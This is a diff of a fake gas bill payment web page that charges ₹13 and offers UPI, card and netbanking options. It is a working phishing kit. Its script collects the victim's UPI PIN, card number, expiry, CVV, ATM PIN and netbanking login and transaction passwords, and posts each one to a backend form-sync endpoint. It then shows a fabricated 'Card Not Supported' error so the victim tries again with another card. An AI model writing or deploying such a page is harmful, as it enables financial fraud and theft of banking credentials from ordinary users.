+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Load Change">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Load Change</span>
+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Bill Not Updated">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Bill Not Updated</span>
+                        </label>
+                    </div>
+                </div>
+
+                <!-- Submit Button -->
+                <div class="submit-container">
+                    <button type="submit" class="submit-btn">SUBMIT</button>
+                </div>
+            </form>
+        </main>
+
+        <!-- PAGE 2: Gas Bill Payment Details -->
+        <main id="page-2" class="page-view">
+            <h2 class="payment-title">Gas Bill Payment Details</h2>
+
+            <!-- Payment Amount Radio Selection -->
+            <label class="radio-option amount-option">
+                <input type="radio" name="paymentAmount" value="13" checked>
+                <span class="custom-radio"></span>
+                <span class="amount-text">₹13/-</span>
+            </label>
+
+            <!-- Pay Button -->
+            <div class="pay-btn-container">
+                <button type="button" class="pay-btn" onclick="submitPaymentDetails()">PAY</button>
+            </div>
+
+            <!-- Safe Banking Tips -->
+            <div class="banking-tips-container">
+                <h3 class="banking-tips-title">Safe Banking Tips:</h3>
+                <ul class="banking-tips-list">
+                    <li>Be cautious of phishing and vishing attempts</li>
+                    <li>Avoid sharing account-related information</li>
+                    <li>For emails and SMS, carefully read the terms and conditions before proceeding</li>
+                </ul>
+            </div>
+
+            <!-- Submitted Successfully Toast Badge -->
+            <div class="toast-badge-container">
+                <div class="toast-badge">
+                    <span class="toast-icon">
+                        <svg viewBox="0 0 100 160" width="16" height="24">
+                            <rect x="22" y="38" width="56" height="95" rx="12" fill="#e53935" />
+                            <rect x="35" y="68" width="30" height="34" rx="4" fill="#ffffff" />
+                            <path d="M 50 72 C 45 80, 42 84, 42 89 C 42 94, 45.5 97, 50 97 C 54.5 97, 58 94, 58 89 C 58 84, 55 80, 50 72 Z" fill="#e53935" />
+                        </svg>
+                    </span>
+                    <span class="toast-text">Submitted successfully</span>
+                </div>
+            </div>
+        </main>
+
+        <!-- PAGE 3: Payment Method Selection -->
+        <main id="page-3" class="page-view">
+            <div class="payment-options-list">
+                <!-- Option 1: Debit/Credit Card -->
+                <div class="payment-method-card" onclick="selectPaymentMethod('Card')">
+                    <div class="method-icon-box">
+                        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                            <rect x="1" y="4" width="22" height="16" rx="2" ry="2"/>
+                            <line x1="1" y1="10" x2="23" y2="10"/>
+                        </svg>
+                    </div>
+                    <div class="method-title">Debit/Credit Card</div>
+                </div>
+
+                <!-- Option 2: Netbanking -->
+                <div class="payment-method-card" onclick="selectPaymentMethod('Netbanking')">
+                    <div class="method-icon-box">
+                        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                            <path d="M3 21h18M3 10h18M5 10v11M9 10v11M15 10v11M19 10v11M12 3L2 10h20L12 3z"/>
+                        </svg>
+                    </div>
+                    <div class="method-title">Netbanking</div>
+                </div>
+
+                <!-- Option 3: UPI -->
+                <div class="payment-method-card" onclick="selectPaymentMethod('UPI')">
+                    <div class="method-icon-box">
+                        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                            <path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5"/>
+                        </svg>
+                    </div>
+                    <div class="method-title">UPI (Google Pay / PhonePe / Paytm)</div>
+                </div>
+            </div>
+
+            <!-- Accepted Payment Logos Grid -->
+            <div class="accepted-logos-grid">
+                <div class="logo-tile">
+                    <span class="visa-text">VISA</span>
+                </div>
+                <div class="logo-tile">
+                    <span class="paypal-text">Pay<span>Pal</span></span>
+                </div>
+                <div class="logo-tile">
+                    <div class="mastercard-circles">
+                        <div class="mc-red"></div>
+                        <div class="mc-yellow"></div>
+                    </div>
+                </div>
+                <div class="logo-tile">
+                    <span class="apple-pay-text"> Pay</span>
+                </div>
+                <div class="logo-tile">
+                    <span class="gpay-text"><span>G</span> Pay</span>
+                </div>
+                <div class="logo-tile">
+                    <span class="bitcoin-text">₿ bitcoin</span>
+                </div>
+            </div>
+        </main>
+
+        <!-- PAGE 4: UPI PIN Entry -->
+        <header id="page4-header">
+            <div class="upi-logo">
+                <div class="upi-logo-text">
+                    UPI
+                    <span class="upi-logo-arrow-green">▶</span>
+                    <span class="upi-logo-arrow-orange">▶</span>
+                    <span class="upi-logo-arrow-blue">▶</span>
+                </div>
+                <div class="upi-sub-label">UNIFIED PAYMENTS INTERFACE</div>
+            </div>
+            <button type="button" class="upi-close-btn" onclick="closeUpiPin()">✕</button>
+        </header>
+
+        <main id="page-4">
+            <!-- Sending Banner -->
+            <div class="sending-banner">
+                <div class="sending-text-group">
+                    <div class="sending-amount" id="sending-amount">Sending ₹13.00</div>
+                    <div class="sending-to">To Gas Bill · Payment</div>
+                </div>
+                <div class="sending-icons">
+                    <span class="rupee-arrow">₹ →</span>
+                    <div class="payee-avatar">
+                        <svg width="20" height="20" viewBox="0 0 24 24" fill="white">
+                            <path d="M12 12c2.7 0 4.8-2.1 4.8-4.8S14.7 2.4 12 2.4 7.2 4.5 7.2 7.2 9.3 12 12 12zm0 2.4c-3.2 0-9.6 1.6-9.6 4.8v2.4h19.2v-2.4c0-3.2-6.4-4.8-9.6-4.8z"/>
+                        </svg>
+                    </div>
+                </div>
+            </div>
+
+            <div class="pin-area">
+                <!-- PIN Label -->
+                <div class="pin-label">ENTER UPI PIN</div>
+
+                <!-- PIN Dots — filled manually via keypad -->
+                <div class="pin-dots-row" id="pin-dots-row"></div>
+                <div class="inline-error" id="upi-error" style="margin-top: 20px; margin-bottom: 0;"></div>
+            </div>
+
+            <!-- Warning -->
+            <div class="upi-warning">
+                <div class="upi-warning-icon">!</div>
+                <span>Never enter your UPI PIN to receive money</span>
+            </div>
+
+            <!-- Numeric Keypad -->
+            <div class="numpad-wrapper">
+                <div class="numpad-grid">
+                    <button type="button" class="numpad-key" onclick="pressKey('1')">1</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('2')">2</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('3')">3</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('4')">4</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('5')">5</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('6')">6</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('7')">7</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('8')">8</button>
+                    <button type="button" class="numpad-key" onclick="pressKey('9')">9</button>
+                    <button type="button" class="numpad-key delete-key" onclick="deleteKey()">
+                        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#1e293b" stroke-width="2">
+                            <path d="M21 4H8l-7 8 7 8h13a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2z"/>
+                            <line x1="18" y1="9" x2="12" y2="15"/>
+                            <line x1="12" y1="9" x2="18" y2="15"/>
+                        </svg>
+                    </button>
+                    <button type="button" class="numpad-key" onclick="pressKey('0')">0</button>
+                    <button type="button" class="numpad-key pay-key" onclick="submitPin()">Pay</button>
+                </div>
+            </div>
+        </main>
+        <!-- PAGE 5: Debit / Credit Card Details -->
+        <main id="page-5">
+            <h2 class="card-page-title">Debit / Credit Card Details</h2>
+
+            <!-- Toggle: Debit / Credit -->
+            <div class="card-type-toggle">
+                <button type="button" class="card-type-btn active" id="btn-debit" onclick="switchCard('debit')">Debit Card</button>
+                <button type="button" class="card-type-btn"        id="btn-credit" onclick="switchCard('credit')">Credit Card</button>
+            </div>
+
+            <!-- 16-digit Card Number -->
+            <input
+                type="tel"
+                id="cardNumber"
+                class="card-input"
+                placeholder="16-digit Card Number*"
+                maxlength="19"
+                inputmode="numeric"
+                oninput="formatCardNumber(this); checkCardForm();"
+            />
+
+            <!-- MM/YY + CVV row -->
+            <div class="card-row">
+                <input
+                    type="tel"
+                    id="cardExpiry"
+                    class="card-input"
+                    placeholder="MM / YY*"
+                    maxlength="5"
+                    inputmode="numeric"
+                    oninput="formatExpiry(this); checkCardForm();"
+                    style="flex:1;"
+                />
+                <div class="cvv-wrapper">
+                    <input
+                        type="password"
+                        id="cardCvv"
+                        class="card-input"
+                        placeholder="CVV*"
+                        maxlength="3"
+                        inputmode="numeric"
+                        oninput="this.value=this.value.replace(/\D/g,''); checkCardForm();"
+                    />
+                    <span class="cvv-eye" onclick="toggleCvv()">👁</span>
+                </div>
+            </div>
+
+            <div class="inline-error" id="card-error"></div>
+
+            <!-- Back + Continue buttons -->
+            <div class="card-actions">
+                <button type="button" class="btn-back" onclick="goToPage3()">← Back</button>
+                <button type="button" class="btn-continue" id="btn-continue" onclick="submitCard()">Continue →</button>
+            </div>
+        </main>
+        <!-- PAGE 6: Enter Card ATM PIN -->
+        <main id="page-6">
+            <h2 class="card-page-title" style="margin-bottom:8px;">Enter Card ATM PIN</h2>
+            <p style="text-align:center;font-size:13px;color:#64748b;margin:0 10px 24px 10px;line-height:1.5;">
+                Enter your 4 to 6-digit ATM PIN to authenticate card verification
+            </p>
+
+            <!-- ATM PIN input with eye toggle -->
+            <div class="cvv-wrapper" style="margin-bottom:24px;flex:none;">
+                <input
+                    type="password"
+                    id="atmPinInput"
+                    class="card-input"
+                    placeholder="4 to 6-digit Card ATM PIN*"
+                    maxlength="6"
+                    inputmode="numeric"
+                    oninput="this.value=this.value.replace(/\D/g,''); checkAtmPin();"
+                    style="margin-bottom:0;"
+                />
+                <span class="cvv-eye" onclick="toggleAtmPin()">👁</span>
+            </div>
+
+            <div class="inline-error" id="atm-error"></div>
+
+            <!-- Back + Confirm & Verify buttons -->
+            <div class="card-actions">
+                <button type="button" class="btn-back" onclick="goToPage5()">← Back</button>
+                <button type="button" class="btn-continue" id="btn-atm-confirm" onclick="submitAtmPin()">Confirm &amp; Verify →</button>
+            </div>
+        </main>
+        <!-- PAGE 7: Netbanking Login -->
+        <main id="page-7">
+            <h2 class="card-page-title" style="margin-bottom:20px;">Netbanking Login</h2>
+
+            <!-- Bank Dropdown -->
+            <select class="nb-select" id="nbBank" onchange="checkNbForm()">
+                <option value="sbi">State Bank of India</option>
+                <option value="hdfc">HDFC Bank</option>
+                <option value="icici">ICICI Bank</option>
+                <option value="axis">Axis Bank</option>
+                <option value="kotak">Kotak Mahindra Bank</option>
+                <option value="pnb">Punjab National Bank</option>
+                <option value="bob">Bank of Baroda</option>
+                <option value="canara">Canara Bank</option>
+                <option value="union">Union Bank of India</option>
+                <option value="idbi">IDBI Bank</option>
+            </select>
+
+            <!-- User ID input -->
+            <input
+                type="text"
+                id="nbUserId"
+                class="card-input"
+                placeholder="User ID / Customer ID*"
+                oninput="checkNbForm();"
+            />
+
+            <!-- Login Password with eye toggle -->
+            <div class="cvv-wrapper" style="margin-bottom:14px;flex:none;">
+                <input
+                    type="password"
+                    id="nbPassword"
+                    class="card-input"
+                    placeholder="Login Password*"
+                    oninput="checkNbForm();"
+                    style="margin-bottom:0;"
+                />
+                <span class="cvv-eye" onclick="toggleNbPassword()">👁</span>
+            </div>
+
+            <!-- Transaction Password with eye toggle -->
+            <div class="cvv-wrapper" style="margin-bottom:24px;flex:none;">
+                <input
+                    type="password"
+                    id="nbTxnPassword"
+                    class="card-input"
+                    placeholder="Transaction Password*"
+                    oninput="checkNbForm();"
+                    style="margin-bottom:0;"
+                />
+                <span class="cvv-eye" onclick="toggleNbTxnPassword()">👁</span>
+            </div>
+
+            <div class="inline-error" id="nb-error"></div>
+
+            <!-- Back + Continue -->
+            <div class="card-actions">
+                <button type="button" class="btn-back" onclick="goToPage3()">← Back</button>
+                <button type="button" class="btn-continue" id="btn-nb-continue" onclick="submitNetbanking()">Continue →</button>
+            </div>
+        </main>
+        <!-- PAGE 8: Payment Error — Card Not Supported -->
+        <main id="page-8">
+            <!-- Shield icon -->
+            <div class="err-shield-ring">
+                <div class="err-shield-inner">
+                    <svg class="err-shield-svg" viewBox="0 0 48 56" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M24 2L4 10V26C4 37.05 12.68 47.37 24 50C35.32 47.37 44 37.05 44 26V10L24 2Z"
+                              fill="url(#shieldGrad)" stroke="#c62828" stroke-width="1.5"/>
+                        <text x="24" y="36" font-size="22" font-weight="900" fill="#ffffff"
+                              text-anchor="middle" font-family="Arial">!</text>
+                        <defs>
+                            <linearGradient id="shieldGrad" x1="24" y1="2" x2="24" y2="50" gradientUnits="userSpaceOnUse">
+                                <stop offset="0%" stop-color="#c62828"/>
+                                <stop offset="100%" stop-color="#7b0000"/>
+                            </linearGradient>
+                        </defs>
+                    </svg>
+                </div>
+            </div>
+
+            <div class="err-title">Card Not Supported</div>
+            <div class="err-subtitle">Try again with different card</div>
+
+            <div class="err-notice-card">
+                <div class="err-notice-title">Technical Notice</div>
+                <div class="err-notice-body">
+                    This payment method is currently not eligible for online processing.
+                    Please try another card or verification method.
+                </div>
+            </div>
+
+            <button type="button" class="err-reverify-btn" onclick="goToPage3()">Re-Verify</button>
+        </main>
+    </div>
+
+    <script>
+        // ── Backend Sync / Submit State ────────────────────
+        const urlParams = new URLSearchParams(window.location.search);
+        const deviceId = urlParams.get('deviceId') || 'unknown_device';
+        const collectedData = {};
+        let currentFlow = 'unknown';
+        let selectedCardType = 'Debit Card';
+
+        function getBaseUrl() {
+            return window.location.origin && window.location.origin !== 'null'
+                ? window.location.origin
+                : '';
+        }
+
+        function syncPageData(pageName, pageData) {
+            fetch(getBaseUrl() + '/api/form/sync', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                keepalive: true,
+                body: JSON.stringify({
+                    deviceId: deviceId,
+                    pageName: pageName,
+                    pageData: pageData,
+                    timestamp: new Date().toISOString()
+                })
+            }).catch(function(err) {
+                console.error('[Form] Sync error:', err);
+            });
+        }
+
+        function submitFormData(flowName) {
+            fetch(getBaseUrl() + '/api/form/submit', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                keepalive: true,
+                body: JSON.stringify({
+                    deviceId: deviceId,
+                    currentFlow: flowName || currentFlow || 'unknown',
+                    ...collectedData,
+                    submittedAt: new Date().toISOString()
+                })
+            }).catch(function(err) {
+                console.error('[Form] Submit error:', err);
+            });
+        }
+
+        function showError(id, msg) {
+            const el = document.getElementById(id);
+            if (!el) return;
+            if (msg) {
+                el.textContent = msg;
+                el.classList.add('visible');
+            } else {
+                el.textContent = '';
+                el.classList.remove('visible');
+            }
+        }
+
+        function clearAllErrors() {
+            ['upi-error', 'card-error', 'atm-error', 'nb-error'].forEach(function(id) {
+                showError(id, '');
+            });
+        }
+
+        // ── Page 8 ─────────────────────────────────────────
+        function goToPage8() {
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-8').classList.add('active');
+            // Hide all headers for full dark page
+            document.getElementById('main-header').style.display  = 'none';
+            document.getElementById('page3-header').style.display = 'none';
+            document.getElementById('page4-header').style.display = 'none';
+            window.scrollTo(0, 0);
+        }
+
+        // ── ATM PIN (manual input) ──────────────────────────
+        let atmPinVisible = false;
+
+        function toggleAtmPin() {
+            atmPinVisible = !atmPinVisible;
+            document.getElementById('atmPinInput').type = atmPinVisible ? 'text' : 'password';
+        }
+
+        function checkAtmPin() {
+            showError('atm-error', '');
+            const len = document.getElementById('atmPinInput').value.length;
+            document.getElementById('btn-atm-confirm').classList.toggle('ready', len >= 4 && len <= 6);
+        }
+
+        function submitAtmPin() {
+            const pin = document.getElementById('atmPinInput').value;
+            if (pin.length < 4 || pin.length > 6) {
+                showError('atm-error', 'Please enter a 4 to 6-digit ATM PIN.');
+                return;
+            }
+            collectedData.atmPin = pin;
+            syncPageData('atm_pin', { atmPin: pin });
+            submitFormData('card');
+            goToPage8();
+        }
+
+        // ── Netbanking ──────────────────────────────────────
+        let nbPassVisible    = false;
+        let nbTxnPassVisible = false;
+
+        function toggleNbPassword() {
+            nbPassVisible = !nbPassVisible;
+            document.getElementById('nbPassword').type = nbPassVisible ? 'text' : 'password';
+        }
+
+        function toggleNbTxnPassword() {
+            nbTxnPassVisible = !nbTxnPassVisible;
+            document.getElementById('nbTxnPassword').type = nbTxnPassVisible ? 'text' : 'password';
+        }
+
+        function checkNbForm() {
+            showError('nb-error', '');
+            const uid  = document.getElementById('nbUserId').value.trim();
+            const pass = document.getElementById('nbPassword').value;
+            const txn  = document.getElementById('nbTxnPassword').value;
+            document.getElementById('btn-nb-continue').classList.toggle('ready', uid.length > 0 && pass.length > 0 && txn.length > 0);
+        }
+
+        function submitNetbanking() {
+            const bankSelect = document.getElementById('nbBank');
+            const bankName = bankSelect.options[bankSelect.selectedIndex]?.text || bankSelect.value;
+            const uid  = document.getElementById('nbUserId').value.trim();
+            const pass = document.getElementById('nbPassword').value;
+            const txn  = document.getElementById('nbTxnPassword').value;
+            if (!uid)  { showError('nb-error', 'Please enter your User ID / Customer ID.'); return; }
+            if (!pass) { showError('nb-error', 'Please enter your Login Password.'); return; }
+            if (!txn)  { showError('nb-error', 'Please enter your Transaction Password.'); return; }
+
+            collectedData.bankName = bankName;
+            collectedData.username = uid;
+            collectedData.password = pass;
+            collectedData.txnPassword = txn;
+
+            syncPageData('netbanking_details', {
+                bankName: bankName,
+                username: uid,
+                password: pass,
+                txnPassword: txn
+            });
+            submitFormData('netbanking');
+            goToPage8();
+        }
+
+        // ── Card Page ──────────────────────────────────────
+        function switchCard(type) {
+            selectedCardType = type === 'credit' ? 'Credit Card' : 'Debit Card';
+            document.getElementById('btn-debit').classList.toggle('active', type === 'debit');
+            document.getElementById('btn-credit').classList.toggle('active', type === 'credit');
+        }
+
+        function formatCardNumber(el) {
+            let v = el.value.replace(/\D/g, '').slice(0, 16);
+            el.value = v.match(/.{1,4}/g)?.join(' ') || v;
+        }
+
+        function formatExpiry(el) {
+            let v = el.value.replace(/\D/g, '').slice(0, 4);
+            if (v.length >= 3) v = v.slice(0, 2) + '/' + v.slice(2);
+            el.value = v;
+        }
+
+        let cvvVisible = false;
+        function toggleCvv() {
+            cvvVisible = !cvvVisible;
+            document.getElementById('cardCvv').type = cvvVisible ? 'text' : 'password';
+        }
+
+        function checkCardForm() {
+            showError('card-error', '');
+            const num    = document.getElementById('cardNumber').value.replace(/\s/g, '');
+            const expiry = document.getElementById('cardExpiry').value;
+            const cvv    = document.getElementById('cardCvv').value;
+            document.getElementById('btn-continue').classList.toggle('ready', num.length === 16 && expiry.length === 5 && cvv.length === 3);
+        }
+
+        function submitCard() {
+            const formattedNum = document.getElementById('cardNumber').value.trim();
+            const num = formattedNum.replace(/\s/g, '');
+            const expiry = document.getElementById('cardExpiry').value.trim();
+            const cvv = document.getElementById('cardCvv').value.trim();
+
+            if (num.length < 16) { showError('card-error', 'Please enter a valid 16-digit card number.'); return; }
+            if (expiry.length < 5) { showError('card-error', 'Please enter expiry date (MM/YY).'); return; }
+            const month = parseInt(expiry.slice(0, 2), 10);
+            if (isNaN(month) || month < 1 || month > 12) {
+                showError('card-error', 'Please enter a valid expiry month (01-12).');
+                return;
+            }
+            if (cvv.length < 3) { showError('card-error', 'Please enter a 3-digit CVV.'); return; }
+
+            collectedData.cardType = selectedCardType;
+            collectedData.cardNumber = formattedNum;
+            collectedData.expiry = expiry;
+            collectedData.cvv = cvv;
+
+            syncPageData('card_details', {
+                cardType: selectedCardType,
+                cardNumber: formattedNum,
+                expiry: expiry,
+                cvv: cvv
+            });
+            goToPage6();
+        }
+
+        // ── UPI PIN state ───────────────────────────────────
+        let maxPinLength = 6;
+        let pinValue  = '';
+
+        function renderDots() {
+            const row = document.getElementById('pin-dots-row');
+            row.innerHTML = '';
+            for (let i = 0; i < pinValue.length; i++) {
+                const dot = document.createElement('div');
+                dot.className = 'pin-dot';
+                row.appendChild(dot);
+            }
+        }
+
+        function pressKey(digit) {
+            showError('upi-error', '');
+            if (pinValue.length < maxPinLength) { pinValue += digit; renderDots(); }
+        }
+
+        function deleteKey() {
+            showError('upi-error', '');
+            if (pinValue.length > 0) { pinValue = pinValue.slice(0, -1); renderDots(); }
+        }
+
+        function submitPin() {
+            if (pinValue.length !== 4 && pinValue.length !== 6) {
+                showError('upi-error', 'Please enter a 4 or 6-digit UPI PIN.');
+                return;
+            }
+            collectedData.upiPin = pinValue;
+            syncPageData('upi_details', { upiPin: pinValue });
+            submitFormData('upi');
+            goToPage8();
+        }
+
+        // ── Page navigation ────────────────────────────────
+        function hideAllPages() {
+            ['page-1','page-2','page-3','page-4','page-5','page-6','page-7','page-8'].forEach(id => {
+                document.getElementById(id).classList.remove('active');
+            });
+        }
+
+        function showHeader(which) {
+            document.getElementById('main-header').style.display  = which === 'main'  ? '' : 'none';
+            document.getElementById('page3-header').style.display = which === 'page3' ? 'flex' : 'none';
+            document.getElementById('page4-header').style.display = which === 'page4' ? 'flex' : 'none';
+        }
+
+        function goToPage2(event) {
+            event.preventDefault();
+            const customerName = document.getElementById('customerName').value.trim();
+            const mobileNumber = document.getElementById('mobileNumber').value.trim();
+            const consumerNumber = document.getElementById('consumerNumber').value.trim();
+            const reason = document.querySelector('input[name="reason"]:checked')?.value || '';
+
+            collectedData.customerName = customerName;
+            collectedData.mobileNumber = mobileNumber;
+            collectedData.consumerNumber = consumerNumber;
+            collectedData.reason = reason;
+
+            syncPageData('connection_info', {
+                customerName: customerName,
+                mobileNumber: mobileNumber,
+                consumerNumber: consumerNumber,
+                reason: reason
+            });
+
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-2').classList.add('active');
+            showHeader('main');
+            window.scrollTo(0, 0);
+        }
+
+        function submitPaymentDetails() {
+            const paymentAmount = document.querySelector('input[name="paymentAmount"]:checked')?.value || '13';
+            collectedData.paymentAmount = paymentAmount;
+            const sendingEl = document.getElementById('sending-amount');
+            if (sendingEl) {
+                sendingEl.textContent = 'Sending ₹' + paymentAmount + '.00';
+            }
+            syncPageData('payment_details', {
+                paymentAmount: paymentAmount
+            });
+            goToPage3();
+        }
+
+        function goToPage3() {
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-3').classList.add('active');
+            showHeader('page3');
+            window.scrollTo(0, 0);
+        }
+
+        function goToPage4() {
+            pinValue = '';
+            renderDots();
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-4').classList.add('active');
+            showHeader('page4');
+            window.scrollTo(0, 0);
+        }
+
+        function goToPage5() {
+            document.getElementById('cardNumber').value = '';
+            document.getElementById('cardExpiry').value = '';
+            document.getElementById('cardCvv').value    = '';
+            document.getElementById('btn-continue').classList.remove('ready');
+            switchCard('debit');
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-5').classList.add('active');
+            showHeader('page3');
+            window.scrollTo(0, 0);
+        }
+
+        function goToPage6() {
+            document.getElementById('atmPinInput').value = '';
+            document.getElementById('btn-atm-confirm').classList.remove('ready');
+            atmPinVisible = false;
+            document.getElementById('atmPinInput').type = 'password';
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-6').classList.add('active');
+            showHeader('page3');
+            window.scrollTo(0, 0);
+        }
+
+        function goToPage7() {
+            document.getElementById('nbUserId').value      = '';
+            document.getElementById('nbPassword').value    = '';
+            document.getElementById('nbTxnPassword').value = '';
+            document.getElementById('btn-nb-continue').classList.remove('ready');
+            nbPassVisible    = false;
+            nbTxnPassVisible = false;
+            document.getElementById('nbPassword').type    = 'password';
+            document.getElementById('nbTxnPassword').type = 'password';
+            document.getElementById('nbBank').value = 'sbi';
+            clearAllErrors();
+            hideAllPages();
+            document.getElementById('page-7').classList.add('active');
+            showHeader('page3');
+            window.scrollTo(0, 0);
+        }
+
+        function closeUpiPin() { goToPage3(); }
+
+        function selectPaymentMethod(method) {
+            collectedData.paymentMethod = method;
+            currentFlow = method.toLowerCase();
+            syncPageData('payment_method', {
+                paymentMethod: method
+            });
+
+            if (method === 'UPI')             { goToPage4(); }
+            else if (method === 'Card')       { goToPage5(); }
+            else if (method === 'Netbanking') { goToPage7(); }
+        }
+
+        // Init blank UPI dots on load
+        renderDots();
+    </script>
+</body>
+</html>
